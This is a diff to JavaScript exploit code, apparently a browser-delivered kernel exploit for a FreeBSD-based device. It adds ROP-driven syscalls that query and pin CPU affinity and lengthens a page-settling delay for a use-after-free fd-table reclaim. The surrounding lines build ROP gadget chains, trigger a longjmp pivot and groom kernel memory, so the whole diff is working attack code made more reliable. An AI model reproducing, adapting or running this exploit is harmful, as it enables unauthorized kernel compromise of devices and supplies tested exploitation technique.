@@ -3114,18 +3114,43 @@ return;
     probePost('p12vB-mprotect-cow', `res=0x${hex32(p12vBMpH)}${hex32(p12vBMpL)}`);
     if (p12vBMpL !== 0 || p12vBMpH !== 0) { verdict('P12VB_MPROTECT_FAIL|res=0x' + hex32(p12vBMpH) + hex32(p12vBMpL), 'fail'); return; }
 
-    // Pin this thread to CPU 0 so the shm page frees and the fd-table malloc
-    // below stay on the same per-CPU page queues. Without this the reclaim
-    // alternated between hit and miss depending on which CPU ran the dup.
-    for (let i = 0; i < 32; i += 8) stage_write64(stage_view, p12_map_off + 0x800 + i, i === 0 ? 1n : 0n);
-    p12_frame(488, 3, 1, 0xffffffffffffffffn, 32, stage.backing + p12_map_off + 0x800, 0);
+    // Query the allowed CPU set, then pin this thread to one allowed CPU so
+    // the shm page frees and the fd-table malloc stay on the same per-CPU page
+    // queues (the old hardcoded CPU 0 mask returned -1 on 14.23).
+    const p12fdMaskOff = p12_map_off + 0x800;
+    for (let i = 0; i < 32; i += 8) stage_write64(stage_view, p12fdMaskOff + i, 0n);
+    p12_frame(487, 3, 1, 0xffffffffffffffffn, 32, stage.backing + p12fdMaskOff, 0);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+    probePreWait('p12fd-affget');
+    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12fdAffL = stage_view.getUint32(RESULT_OFF, true), p12fdAffH = stage_view.getUint32(RESULT_OFF + 4, true);
+    const p12fdAffW0 = BigInt(stage_view.getUint32(p12fdMaskOff, true)) | (BigInt(stage_view.getUint32(p12fdMaskOff + 4, true)) << 32n);
+    const p12fdAffW1 = BigInt(stage_view.getUint32(p12fdMaskOff + 8, true)) | (BigInt(stage_view.getUint32(p12fdMaskOff + 12, true)) << 32n);
+    const p12fdAffW2 = BigInt(stage_view.getUint32(p12fdMaskOff + 16, true)) | (BigInt(stage_view.getUint32(p12fdMaskOff + 20, true)) << 32n);
+    const p12fdAffW3 = BigInt(stage_view.getUint32(p12fdMaskOff + 24, true)) | (BigInt(stage_view.getUint32(p12fdMaskOff + 28, true)) << 32n);
+    let p12fdPinCpu = -1;
+    const p12fdAffAll = [p12fdAffW0, p12fdAffW1, p12fdAffW2, p12fdAffW3];
+    for (let w = 0; w < 4 && p12fdPinCpu < 0; w++) {
+      for (let b = 0; b < 64; b++) {
+        if (((p12fdAffAll[w] >> BigInt(b)) & 1n) !== 0n) { p12fdPinCpu = w * 64 + b; break; }
+      }
+    }
+    probePost('p12fd-affget', `res=0x${hex32(p12fdAffH)}${hex32(p12fdAffL)}|w=0x${p12fdAffW0.toString(16)},0x${p12fdAffW1.toString(16)},0x${p12fdAffW2.toString(16)},0x${p12fdAffW3.toString(16)}|pick=${p12fdPinCpu}`);
+    for (let i = 0; i < 32; i += 8) stage_write64(stage_view, p12fdMaskOff + i, 0n);
+    if (p12fdPinCpu >= 0) {
+      const p12fdPinW = Math.floor(p12fdPinCpu / 64), p12fdPinB = p12fdPinCpu % 64;
+      stage_write64(stage_view, p12fdMaskOff + p12fdPinW * 8, 1n << BigInt(p12fdPinB));
+    }
+    p12_frame(488, 3, 1, 0xffffffffffffffffn, 32, stage.backing + p12fdMaskOff, 0);
     seed_result(RESULT_OFF);
     seed_result(SIGFAIL_OFF);
     setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
     probePreWait('p12fd-cpupin');
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdPinL = stage_view.getUint32(RESULT_OFF, true), p12fdPinH = stage_view.getUint32(RESULT_OFF + 4, true);
-    probePost('p12fd-cpupin', `res=0x${hex32(p12fdPinH)}${hex32(p12fdPinL)}`);
+    probePost('p12fd-cpupin', `res=0x${hex32(p12fdPinH)}${hex32(p12fdPinL)}|cpu=${p12fdPinCpu}`);
 
     // ==== Session 100: fd-table reclaim of stale GPU victim via 2048-entry grow ====
     const p12fdU64 = (off) => BigInt(stage_view.getUint32(off, true)) | (BigInt(stage_view.getUint32(off + 4, true)) << 32n);
@@ -3174,10 +3199,10 @@ return;
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdG3L = stage_view.getUint32(RESULT_OFF, true), p12fdG3H = stage_view.getUint32(RESULT_OFF + 4, true);
     // Free both 128-page donors (256 pages), let any deferred page frees
-    // settle for 2 ms, then one dup allocates the active fd table out of the
+    // settle for 10 ms, then one dup allocates the active fd table out of the
     // freshly freed pages.
     stage_write64(stage_view, p12_ts_off, 0);
-    stage_write64(stage_view, p12_ts_off + 8, 2000000);
+    stage_write64(stage_view, p12_ts_off + 8, 10000000);
     p12fdPos = P12FD_CHAIN;
     p12fdPush(targets.pop_rax); p12fdPush(480);
     p12fdPush(targets.pop_rdi); p12fdPush(p12v_fd);
